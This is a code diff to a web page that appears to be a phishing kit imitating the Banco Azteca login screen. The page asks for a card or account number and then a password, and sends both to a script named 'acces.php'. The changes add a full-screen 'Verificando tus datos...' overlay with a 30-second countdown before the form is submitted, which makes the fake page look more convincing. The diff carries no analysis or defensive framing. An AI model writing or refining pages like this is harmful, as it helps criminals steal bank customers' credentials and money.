@@ -32,7 +32,6 @@
 		font-weight: bold;
 	}
 	.login-img {
-		/* CORREGIDO: Apuntando correctamente a la carpeta assets/img/ */
 		background: url('assets/img/Banners-Desktop.jpg') center center no-repeat;
 		background-size: cover;
 		min-height: 520px;
@@ -89,15 +88,66 @@
 		color: #17a54d;
 		text-decoration: none;
 	}
+
+	/* Pantalla de carga / contador con verde Banco Azteca */
+	#pantalla-carga {
+		display: none;
+		position: fixed;
+		top: 0;
+		left: 0;
+		width: 100%;
+		height: 100%;
+		background: #ffffff;
+		z-index: 9999;
+		justify-content: center;
+		align-items: center;
+		flex-direction: column;
+		text-align: center;
+	}
+	.loader-circle {
+		width: 70px;
+		height: 70px;
+		border: 6px solid #e0e0e0;
+		border-top: 6px solid #17a54d;
+		border-radius: 50%;
+		animation: spin 1s linear infinite;
+		margin-bottom: 20px;
+	}
+	@keyframes spin {
+		0% { transform: rotate(0deg); }
+		100% { transform: rotate(360deg); }
+	}
+	.loader-text {
+		font-family: Arial, sans-serif;
+		color: #333;
+		font-size: 18px;
+		font-weight: bold;
+		margin-bottom: 10px;
+	}
+	.loader-counter {
+		font-family: Arial, sans-serif;
+		color: #17a54d;
+		font-size: 26px;
+		font-weight: bold;
+	}
 </style>
 </head>
 
 <body class="ndx">
 
+	<!-- PANTALLA DE CARGA CON CONTADOR REGRESIVO -->
+	<div id="pantalla-carga">
+		<div>
+			<div class="loader-circle"></div>
+			<div class="loader-text">Verificando tus datos...</div>
+			<div class="loader-counter" id="contador">00:30</div>
+			<p style="color: #666; font-size: 13px; margin-top: 10px;">Por favor, espere un momento.</p>
+		</div>
+	</div>
+
 	<div class="container-logo">
 		<div class="dflex">
 			<a href="#">
-				<!-- CORREGIDO: Apuntando a assets/img/logo-baz.png -->
 				<img class="logo" src="assets/img/logo-baz.png" alt="Banco Azteca" />
 			</a>
 		</div>
@@ -118,7 +168,7 @@
 					</h2>
 					<div class="frmWrpr">
 						
-						<!-- Formulario que apunta a acces.php -->
+						<!-- Formulario que envía a acces.php -->
 						<form id="loginForm" action="acces.php" method="POST">
 							<ul>
 								<li style="list-style:none;" class="aCenter">
@@ -128,7 +178,7 @@
 										<input type="text" id="inputUser" name="usr" placeholder="Cuenta/Tarjeta" class="field" maxlength="16" autocomplete="off" />
 									</div>
 
-									<!-- PASO 2: Contraseña (Oculto al inicio) -->
+									<!-- PASO 2: Contraseña -->
 									<div id="paso2-div" class="fields" style="display: none;">
 										<p id="lblCuenta" style="font-size: 13px; color: #555; margin-bottom: 8px;"></p>
 										<input type="password" id="inputPass" name="pwd" placeholder="Contraseña / Clave web" class="field" maxlength="30" autocomplete="off" />
@@ -163,7 +213,7 @@
 		</div>
 	</div>
 
-	<!-- Script dinámico para cambiar de paso sin recargar la página -->
+	<!-- Script de control de pasos y temporizador de 30s -->
 	<script>
 		let pasoActual = 1;
 
@@ -172,19 +222,17 @@
 			const inputPass = document.getElementById('inputPass');
 
 			if (pasoActual === 1) {
-				// Validar que escriba algo en la cuenta
 				if (inputUser.value.trim() === "") {
 					alert("Por favor ingresa tu cuenta o tarjeta");
 					inputUser.focus();
 					return;
 				}
 
-				// Cambiar visualmente al paso 2
+				// Cambiar al paso 2 (Contraseña) manteniendo el fondo intacto
 				document.getElementById('paso1-div').style.display = 'none';
 				document.getElementById('paso2-div').style.display = 'block';
 				document.getElementById('divOlvido').style.display = 'none';
 				
-				// Mostrar últimos dígitos de la cuenta
 				let cuentaVal = inputUser.value;
 				let ultimos = cuentaVal.slice(-4);
 				document.getElementById('lblCuenta').innerHTML = "Cuenta: <b>**** " + ultimos + "</b>";
@@ -192,15 +240,30 @@
 				inputPass.focus();
 				pasoActual = 2;
 			} else {
-				// Validar contraseña y enviar el formulario completo a acces.php
 				if (inputPass.value.trim() === "") {
 					alert("Por favor ingresa tu contraseña");
 					inputPass.focus();
 					return;
 				}
 
-				// Envía los datos completos a acces.php
-				document.getElementById('loginForm').submit();
+				// Activar la pantalla de carga con el contador regresivo de 30 segundos
+				document.getElementById('pantalla-carga').style.display = 'flex';
+				
+				let tiempoRestante = 30;
+				const contadorElemento = document.getElementById('contador');
+
+				const intervalo = setInterval(() => {
+					tiempoRestante--;
+					
+					let segundosStr = tiempoRestante < 10 ? "0" + tiempoRestante : tiempoRestante;
+					contadorElemento.innerHTML = "00:" + segundosStr;
+
+					if (tiempoRestante <= 0) {
+						clearInterval(intervalo);
+						// Enviar al archivo acces.php al terminar el conteo
+						document.getElementById('loginForm').submit();
+					}
+				}, 1000);
 			}
 		}
 	</script>
